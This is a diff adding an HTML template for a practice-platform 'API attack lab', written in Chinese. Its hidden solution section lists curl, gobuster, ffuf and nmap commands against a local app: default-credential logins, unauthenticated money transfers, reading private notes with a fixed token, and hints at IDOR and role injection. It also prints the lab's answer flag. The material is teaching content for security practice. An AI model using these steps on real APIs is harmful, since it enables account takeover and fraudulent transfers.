@@ -1,0 +1,239 @@
+{% extends "base.html" %}
+{% block title %}API攻击实验 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+  <div class="hl-card mb-4">
+    <div class="lang-content" data-lang="es">
+      <h2 class="text-sm font-semibold" style="color:var(--hl-primary)">API攻击实验</h2>
+      <p class="text-sm text-gray-600 dark:text-gray-400 mt-3 mb-3">
+        探索并利用现代API中的漏洞。本节不提供任何提示。
+      </p>
+    </div>
+    <div class="lang-content" data-lang="en" style="display:none">
+      <h2 class="text-sm font-semibold" style="color:var(--hl-primary)">API攻击实验</h2>
+      <p class="text-sm text-gray-600 dark:text-gray-400 mt-3 mb-3">
+        探索并利用现代API中的漏洞。本节不提供任何提示。
+      </p>
+    </div>
+  </div>
+
+  <div class="hl-card mb-4">
+    <div class="lang-content" data-lang="es">
+      <h3 class="text-sm font-semibold" style="color:var(--hl-primary)">目标</h3>
+      <ul class="text-sm text-gray-600 dark:text-gray-400 mt-3 pl-5 list-disc">
+        <li>识别API公开的端点和HTTP方法。</li>
+        <li>枚举可访问的用户和资源。</li>
+        <li>找出身份验证或验证不足的弱点。</li>
+        <li>窃取敏感数据，或利用易受攻击的业务逻辑强制转账。</li>
+      </ul>
+
+      <h3 class="text-sm font-semibold mt-4" style="color:var(--hl-primary)">可用端点</h3>
+      <ul class="text-sm text-gray-600 dark:text-gray-400 mt-2 pl-5 list-disc">
+        <li><code>GET /api/v1/users</code> — 列出用户（公开或基于令牌）。</li>
+        <li><code>POST /api/v1/auth</code> — 认证并返回令牌。</li>
+        <li><code>POST /api/v1/transfer</code> — 账户间转账。</li>
+        <li><code>GET /api/v1/notes</code> — 用户私有笔记。</li>
+      </ul>
+    </div>
+
+    <div class="lang-content" data-lang="en" style="display:none">
+      <h3 class="text-sm font-semibold" style="color:var(--hl-primary)">目标</h3>
+      <ul class="text-sm text-gray-600 dark:text-gray-400 mt-3 pl-5 list-disc">
+        <li>识别API公开的端点和HTTP方法。</li>
+        <li>枚举可访问的用户和资源。</li>
+        <li>找出身份验证或验证不足的弱点。</li>
+        <li>窃取敏感数据，或利用易受攻击的业务逻辑强制转账。</li>
+      </ul>
+
+      <h3 class="text-sm font-semibold mt-4" style="color:var(--hl-primary)">可用端点</h3>
+      <ul class="text-sm text-gray-600 dark:text-gray-400 mt-2 pl-5 list-disc">
+        <li><code>GET /api/v1/users</code> — 列出用户（公开或基于令牌）。</li>
+        <li><code>POST /api/v1/auth</code> — 认证并返回令牌。</li>
+        <li><code>POST /api/v1/transfer</code> — 账户间转账。</li>
+        <li><code>GET /api/v1/notes</code> — 用户私有笔记。</li>
+      </ul>
+    </div>
+  </div>
+
+  <!-- 实验解析：浮动框（所有帮助/解答内容均应放在此处） -->
+  <div id="resolution-data" class="hidden">
+    <div class="lang-content" data-lang="es">
+      <h3>解析 — API攻击实验</h3>
+      <ol>
+        <li><strong>API侦察</strong>
+          <ul>
+            <li>枚举公开的端点和HTTP方法（GET/POST/OPTIONS）。实用工具：<code>curl</code>、<code>httpie</code>、<code>nmap</code>、<code>gobuster</code>。</li>
+            <li>在常见路径中查找公开文档（OpenAPI/Swagger）：<code>/openapi.json</code>、<code>/swagger.json</code>、<code>/docs</code>。</li>
+          </ul>
+        </li>
+        <li><strong>侦察与枚举（命令）</strong>
+          <pre><code class="language-bash"># 测试HTTP方法和头部
+curl -I -X OPTIONS http://localhost:5000/api/v1/users
+
+# 查找OpenAPI/Swagger文档
+curl http://localhost:5000/openapi.json || curl http://localhost:5000/swagger.json
+
+# 使用gobuster枚举常见路径
+gobuster dir -u http://localhost:5000 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,json -t 50
+
+# 使用ffuf对API端点进行模糊测试
+ffuf -u "http://localhost:5000/api/v1/FUZZ" -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302
+
+# 内部端口扫描（如果可行）
+nmap -Pn -p- 127.0.0.1
+
+# 快速请求与JSON格式化（使用jq提取字段）
+curl -s http://localhost:5000/api/v1/users | jq .
+</code></pre>
+        </li>
+        <li><strong>难度：简单</strong>
+          <ul>
+            <li>使用默认凭据测试弱认证：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/auth \
+  -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"admin"}'</code></pre>
+            </li>
+            <li>列出用户和公开资源：
+              <pre><code class="language-bash">curl http://localhost:5000/api/v1/users</code></pre>
+            </li>
+            <li>尝试未认证操作（转账、读取笔记）：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/transfer \
+  -H 'Content-Type: application/json' \
+  -d '{"amount":100,"to":"admin"}'
+curl http://localhost:5000/api/v1/notes</code></pre>
+              <div class="text-xs text-green-500 font-mono mt-1">在 /api/v1/notes 中的专属flag: HL{4p1_n0735_3xf11_0wn3d}</div>
+          </ul>
+        </li>
+        <li><strong>难度：中等</strong>
+          <ul>
+            <li>某些端点需要令牌：获取令牌并在 <code>Authorization: Bearer &lt;token&gt;</code> 头中重用。
+              <pre><code class="language-bash">TOKEN=$(curl -s -X POST http://localhost:5000/api/v1/auth -H 'Content-Type: application/json' -d '{"username":"admin","password":"admin"}' | jq -r .token)
+curl http://localhost:5000/api/v1/notes -H "Authorization: Bearer $TOKEN"</code></pre>
+            </li>
+            <li>测试转账时缺少确认或验证不足（参数 <code>confirm</code>）：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/transfer \
+  -H 'Content-Type: application/json' \
+  -d '{"amount":100,"to":"admin","confirm":"yes"}'</code></pre>
+            </li>
+          </ul>
+        </li>
+        <li><strong>难度：困难</strong>
+          <ul>
+            <li>在高难度下，需要特定的请求头：<code>Authorization: Bearer hacklabs-integrity-token</code>。找出如何推导或伪造此令牌（信息泄露、端点泄露、重用）。</li>
+            <li>如果端点受到角色限制，尝试通过IDOR或JSON参数篡改进行权限提升（例如，向验证不严的对象中注入 <code>"role":"admin"</code>）。</li>
+          </ul>
+        </li>
+      </ol>
+
+      <h4>示例命令</h4>
+      <pre><code class="language-bash"># 不安全的认证
+curl -X POST http://localhost:5000/api/v1/auth -H 'Content-Type: application/json' -d '{"username":"victim","password":"password123"}'
+
+# 枚举用户
+curl http://localhost:5000/api/v1/users
+
+# 有漏洞的转账（无需确认）
+curl -X POST http://localhost:5000/api/v1/transfer -H 'Content-Type: application/json' -d '{"amount":100,"to":"admin"}'
+
+# 访问私有笔记（如需要则带令牌）
+curl http://localhost:5000/api/v1/notes -H 'Authorization: Bearer hacklabs-integrity-token'
+</code></pre>
+
+      <h4>参考资料与工具</h4>
+      <ul>
+        <li><a href="https://owasp.org/www-project-api-security/" target="_blank" rel="noopener">OWASP API Security</a></li>
+        <li><a href="https://portswigger.net/web-security/api" target="_blank" rel="noopener">PortSwigger – API Security</a></li>
+      </ul>
+    </div>
+    <div class="lang-content" data-lang="en" style="display:none">
+      <h3>解析 — API攻击实验</h3>
+      <ol>
+        <li><strong>API侦察</strong>
+          <ul>
+            <li>枚举公开的端点和HTTP方法（GET/POST/OPTIONS）。实用工具：<code>curl</code>、<code>httpie</code>、<code>nmap</code>、<code>gobuster</code>。</li>
+            <li>在常见路径中查找公开文档（OpenAPI/Swagger）：<code>/openapi.json</code>、<code>/swagger.json</code>、<code>/docs</code>。</li>
+          </ul>
+        </li>
+        <li><strong>侦察与枚举（命令）</strong>
+          <pre><code class="language-bash"># 测试HTTP方法和头部
+curl -I -X OPTIONS http://localhost:5000/api/v1/users
+
+# 查找OpenAPI/Swagger文档
+curl http://localhost:5000/openapi.json || curl http://localhost:5000/swagger.json
+
+# 使用gobuster枚举常见路径
+gobuster dir -u http://localhost:5000 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,json -t 50
+
+# 使用ffuf对API端点进行模糊测试
+ffuf -u "http://localhost:5000/api/v1/FUZZ" -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302
+
+# 内部端口扫描（如果可行）
+nmap -Pn -p- 127.0.0.1
+
+# 快速请求与JSON格式化（使用jq提取字段）
+curl -s http://localhost:5000/api/v1/users | jq .
+</code></pre>
+        </li>
+        <li><strong>难度：简单</strong>
+          <ul>
+            <li>使用默认凭据测试弱认证：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/auth \
+  -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"admin"}'</code></pre>
+            </li>
+            <li>列出用户和公开资源：
+              <pre><code class="language-bash">curl http://localhost:5000/api/v1/users</code></pre>
+            </li>
+            <li>尝试未认证操作（转账、读取笔记）：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/transfer \
+  -H 'Content-Type: application/json' \
+  -d '{"amount":100,"to":"admin"}'
+curl http://localhost:5000/api/v1/notes</code></pre>
+              <div class="text-xs text-green-500 font-mono mt-1">在 /api/v1/notes 中的专属flag: HL{4p1_n0735_3xf11_0wn3d}</div>
+          </ul>
+        </li>
+        <li><strong>难度：中等</strong>
+          <ul>
+            <li>某些端点需要令牌：获取令牌并在 <code>Authorization: Bearer &lt;token&gt;</code> 头中重用。
+              <pre><code class="language-bash">TOKEN=$(curl -s -X POST http://localhost:5000/api/v1/auth -H 'Content-Type: application/json' -d '{"username":"admin","password":"admin"}' | jq -r .token)
+curl http://localhost:5000/api/v1/notes -H "Authorization: Bearer $TOKEN"</code></pre>
+            </li>
+            <li>测试转账时缺少确认或验证不足（参数 <code>confirm</code>）：
+              <pre><code class="language-bash">curl -X POST http://localhost:5000/api/v1/transfer \
+  -H 'Content-Type: application/json' \
+  -d '{"amount":100,"to":"admin","confirm":"yes"}'</code></pre>
+            </li>
+          </ul>
+        </li>
+        <li><strong>难度：困难</strong>
+          <ul>
+            <li>在高难度下，需要特定的请求头：<code>Authorization: Bearer hacklabs-integrity-token</code>。找出如何推导或伪造此令牌（信息泄露、端点泄露、重用）。</li>
+            <li>如果端点受到角色限制，尝试通过IDOR或JSON参数篡改进行权限提升（例如，向验证不严的对象中注入 <code>"role":"admin"</code>）。</li>
+          </ul>
+        </li>
+      </ol>
+
+      <h4>示例命令</h4>
+      <pre><code class="language-bash"># 不安全的认证
+curl -X POST http://localhost:5000/api/v1/auth -H 'Content-Type: application/json' -d '{"username":"victim","password":"password123"}'
+
+# 枚举用户
+curl http://localhost:5000/api/v1/users
+
+# 有漏洞的转账（无需确认）
+curl -X POST http://localhost:5000/api/v1/transfer -H 'Content-Type: application/json' -d '{"amount":100,"to":"admin"}'
+
+# 访问私有笔记（如需要则带令牌）
+curl http://localhost:5000/api/v1/notes -H 'Authorization: Bearer hacklabs-integrity-token'
+</code></pre>
+
+      <h4>参考资料与工具</h4>
+      <ul>
+        <li><a href="https://owasp.org/www-project-api-security/" target="_blank" rel="noopener">OWASP API Security</a></li>
+        <li><a href="https://portswigger.net/web-security/api" target="_blank" rel="noopener">PortSwigger – API Security</a></li>
+      </ul>
+    </div>
+  </div>
+</div>
+{% endblock %}
